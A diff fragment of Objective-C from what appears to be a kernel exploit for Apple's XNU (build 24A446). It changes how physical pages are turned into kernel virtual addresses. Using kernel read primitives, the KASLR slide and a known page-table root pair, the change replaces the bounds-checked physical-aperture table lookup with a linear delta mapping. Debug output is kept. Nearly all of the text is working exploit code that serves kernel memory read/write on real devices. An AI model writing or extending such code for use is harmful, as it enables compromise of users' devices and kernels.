@@ -5038,197 +5038,38 @@ static void KSLideLogToContext(void *opaque, const char *message) {
                 failure = @"app page-table root has an invalid aperture offset";
                 break;
             }
-            uint64_t paptTable = 0;
-            if (!readPointer(target->apertureTablePointer + self.slide,
-                             &paptTable, @"physical-aperture table")) break;
-            fprintf(stderr, "APERTURE TABLE: tablePtr=%llx+%llx=%llx paptTable=%llx\n",
-                (unsigned long long)target->apertureTablePointer,
-                (unsigned long long)self.slide,
-                (unsigned long long)(target->apertureTablePointer + self.slide),
-                (unsigned long long)paptTable);
+            // Linear physical-aperture mapping: XNU maps all DRAM at a
+            // fixed offset.  We already know one (physical, virtual) pair
+            // from the page-table root, so:
+            //   kernel_virt = physical + (rootVA - rootPA)
+            // This bypasses the broken PAPT symbol offsets on 24A446.
+            int64_t physToVirtDelta = (int64_t)(rootVA - rootPA);
             [self emit:[NSString stringWithFormat:
-                @"SOCKET_DIAG paptTable=%@ tablePtr=%@+%@ rootVA=%@ rootPA=%@",
-                Hex64(paptTable),
-                Hex64(target->apertureTablePointer), Hex64(self.slide),
-                Hex64(rootVA), Hex64(rootPA)]];
-            // Dump 16 qwords from paptTable to diagnose structure layout
-            for (int batch = 0; batch < 2; batch++) {
-                NSMutableString *dump = [NSMutableString stringWithFormat:
-                    @"PAPT_HEX%d", batch];
-                for (int qi = 0; qi < 8; qi++) {
-                    int idx = batch * 8 + qi;
-                    uint64_t addr = paptTable + (uint64_t)idx * 8;
-                    uint64_t val = 0;
-                    if (IsSocketPreflightPointer(addr) &&
-                        readWord(addr, &val, @"papt-hex-dump")) {
-                        [dump appendFormat:@" [+%02x]=%llx", idx * 8,
-                            (unsigned long long)val];
-                    } else {
-                        [dump appendFormat:@" [+%02x]=ERR", idx * 8];
-                    }
-                }
-                [self emit:dump];
-            }
-            // Also dump the count from apertureCountPointer
-            {
-                uint64_t apertureCount = 0;
-                if (readWord(target->apertureCountPointer + self.slide,
-                             &apertureCount, @"aperture-count")) {
-                    [self emit:[NSString stringWithFormat:
-                        @"APERTURE_COUNT=%llu (%@)",
-                        (unsigned long long)apertureCount,
-                        Hex64(apertureCount)]];
-                }
-            }
+                @"SOCKET_DIAG rootVA=%@ rootPA=%@ physToVirtDelta=%@",
+                Hex64(rootVA), Hex64(rootPA),
+                Hex64((uint64_t)physToVirtDelta)]];
 
-            KRWPAPTRange rangeStorage[16] = {0};
-            KRWPAPTRange *rangeCache = rangeStorage;
-            __block BOOL rangeCountKnown = NO;
-            __block unsigned rangeCount = 0;
-
-            // The app supplies its page address. Each page-table entry
-            // supplies a 16 KiB physical page base. Each live range gives
-            // a physical start, a virtual start, and a count of 16 KiB
-            // pages. Use a range only when start <= page < start + count
-            // * 16 KiB, the arithmetic fits, and the mapped kernel span is
-            // valid. Scan at most 16 ranges, starting with the first range.
-            // Never read a candidate alias before these checks.
-            NSInteger (^tryRange)(unsigned, uint64_t, uint64_t *) =
-                ^NSInteger(unsigned rangeIndex, uint64_t physical,
-                           uint64_t *alias) {
-                KRWPAPTRange *range = &rangeCache[rangeIndex];
-                uint64_t entry = 0, lastField = 0;
-                if (__builtin_add_overflow(paptTable,
-                        (uint64_t)rangeIndex * 24, &entry) ||
-                    __builtin_add_overflow(entry, 16, &lastField) ||
-                    !IsSocketPreflightPointer(entry) ||
-                    !IsSocketPreflightPointer(lastField)) {
-                    failure = @"physical-aperture table entry is invalid";
-                    return -1;
-                }
-                if (!range->boundsLoaded) {
-                    uint64_t countWord = 0;
-                    if (!readWord(entry, &range->physicalStart,
-                                  @"physical-aperture range start") ||
-                        !readWord(lastField, &countWord,
-                                  @"physical-aperture page count")) return -1;
-                    if (countWord > UINT32_MAX) {
-                        failure = @"physical-aperture page count does not fit";
-                        return -1;
-                    }
-                    range->pageCount = (uint32_t)countWord;
-                    range->boundsLoaded = YES;
-                    fprintf(stderr, "APERTURE RANGE[%u]: entry=%llx physStart=%llx pageCount=%u\n",
-                        rangeIndex, (unsigned long long)entry,
-                        (unsigned long long)range->physicalStart,
-                        range->pageCount);
-                    [self emit:[NSString stringWithFormat:
-                        @"APERTURE RANGE[%u] entry=%@ physStart=%@ pageCount=%u",
-                        rangeIndex, Hex64(entry), Hex64(range->physicalStart),
-                        range->pageCount]];
-                }
-                uint64_t span = 0, physicalEnd = 0;
-                if (!range->physicalStart) {
-                    fprintf(stderr, "APERTURE FAIL[%u]: physicalStart is zero\n", rangeIndex);
-                    [self emit:[NSString stringWithFormat:
-                        @"APERTURE FAIL[%u] physicalStart=0 entry=%@ pageCount=%u",
-                        rangeIndex, Hex64(entry), range->pageCount]];
-                    failure = @"physical-aperture range bounds are invalid";
-                    return -1;
-                }
-                if ((range->physicalStart & pageMask) != 0) {
-                    fprintf(stderr, "APERTURE FAIL[%u]: physicalStart=%llx not aligned (pageMask=%llx)\n",
-                        rangeIndex, (unsigned long long)range->physicalStart, (unsigned long long)pageMask);
-                    [self emit:[NSString stringWithFormat:
-                        @"APERTURE FAIL[%u] physicalStart=%@ not aligned pageMask=%@",
-                        rangeIndex, Hex64(range->physicalStart), Hex64(pageMask)]];
-                    failure = @"physical-aperture range bounds are invalid";
-                    return -1;
-                }
-                if (range->pageCount == 0) {
-                    fprintf(stderr, "APERTURE FAIL[%u]: pageCount is zero\n", rangeIndex);
-                    [self emit:[NSString stringWithFormat:
-                        @"APERTURE FAIL[%u] pageCount=0 physicalStart=%@",
-                        rangeIndex, Hex64(range->physicalStart)]];
-                    failure = @"physical-aperture range bounds are invalid";
-                    return -1;
-                }
-                if (range->pageCount > 0x100000) {
-                    fprintf(stderr, "APERTURE FAIL[%u]: pageCount=%u exceeds 0x100000\n",
-                        rangeIndex, range->pageCount);
-                    [self emit:[NSString stringWithFormat:
-                        @"APERTURE FAIL[%u] pageCount=%u exceeds 0x100000 physicalStart=%@",
-                        rangeIndex, range->pageCount, Hex64(range->physicalStart)]];
-                    failure = @"physical-aperture range bounds are invalid";
-                    return -1;
-                }
-                if (__builtin_mul_overflow(range->pageCount,
-                                           kKernelPageSize, &span) ||
-                    __builtin_add_overflow(range->physicalStart, span,
-                                           &physicalEnd)) {
-                    fprintf(stderr, "APERTURE FAIL[%u]: overflow in span computation\n", rangeIndex);
-                    [self emit:[NSString stringWithFormat:
-                        @"APERTURE FAIL[%u] overflow physicalStart=%@ pageCount=%u",
-                        rangeIndex, Hex64(range->physicalStart), range->pageCount]];
-                    failure = @"physical-aperture range bounds are invalid";
-                    return -1;
-                }
-                if (physical < range->physicalStart ||
-                    physical >= physicalEnd) return 0;
-                if (!range->virtualLoaded) {
-                    if (!readPointer(entry + 8, &range->virtualStart,
-                                     @"physical-aperture mapped start"))
-                        return -1;
-                    range->virtualLoaded = YES;
-                }
-                uint64_t mapped = 0, virtualEnd = 0;
-                if ((range->virtualStart & pageMask) != 0 ||
-                    __builtin_add_overflow(range->virtualStart, span,
-                                           &virtualEnd) ||
-                    __builtin_add_overflow(range->virtualStart,
-                            physical - range->physicalStart, &mapped) ||
-                    !IsSocketPreflightPointer(mapped) ||
-                    !IsSocketPreflightPointer(virtualEnd - 1)) {
-                    failure = @"physical-aperture mapped range is invalid";
-                    return -1;
-                }
-                *alias = mapped;
-                [self emit:[NSString stringWithFormat:
-                    @"SOCKET_PAPT_MATCH range=%u physical=%@ alias=%@ pages=%llu",
-                    rangeIndex, Hex64(physical), Hex64(mapped),
-                    (unsigned long long)range->pageCount]];
-                return 1;
-            };
+            // Linear phys→virt mapping using the delta from the known
+            // page-table root pair.  No PAPT symbol lookup needed.
             BOOL (^mapPhysical)(uint64_t, uint64_t *) =
                 ^BOOL(uint64_t physical, uint64_t *alias) {
                 if (!physical || (physical & pageMask) != 0) {
                     failure = @"physical-aperture target is not a 16 KiB page";
                     return NO;
                 }
-                NSInteger found = tryRange(0, physical, alias);
-                if (found != 0) return found > 0;
-                if (!rangeCountKnown) {
-                    uint64_t countPointer = 0, countWord = 0;
-                    if (!readPointer(
-                            target->apertureCountPointer + self.slide,
-                            &countPointer, @"physical-aperture range count") ||
-                        !readWord(countPointer, &countWord,
-                                  @"physical-aperture live range count"))
-                        return NO;
-                    if (countWord == 0 || countWord > 16) {
-                        failure = @"physical-aperture range count is invalid";
-                        return NO;
-                    }
-                    rangeCount = (unsigned)countWord;
-                    rangeCountKnown = YES;
+                uint64_t mapped = physical + (uint64_t)physToVirtDelta;
+                if (!IsSocketPreflightPointer(mapped)) {
+                    [self emit:[NSString stringWithFormat:
+                        @"LINEAR_MAP_FAIL phys=%@ mapped=%@ delta=%@",
+                        Hex64(physical), Hex64(mapped),
+                        Hex64((uint64_t)physToVirtDelta)]];
+                    failure = @"linear phys-to-virt mapping produced invalid address";
+                    return NO;
                 }
-                for (unsigned rangeIndex = 1;
-                     rangeIndex < rangeCount; ++rangeIndex) {
-                    found = tryRange(rangeIndex, physical, alias);
-                    if (found != 0) return found > 0;
-                }
-                failure = @"physical page is absent from aperture ranges";
-                return NO;
+                fprintf(stderr, "LINEAR_MAP phys=%llx -> virt=%llx\n",
+                    (unsigned long long)physical, (unsigned long long)mapped);
+                *alias = mapped;
+                return YES;
             };
 
             uint64_t table = rootVA, tablePhysical[3] = {rootPA, 0, 0};
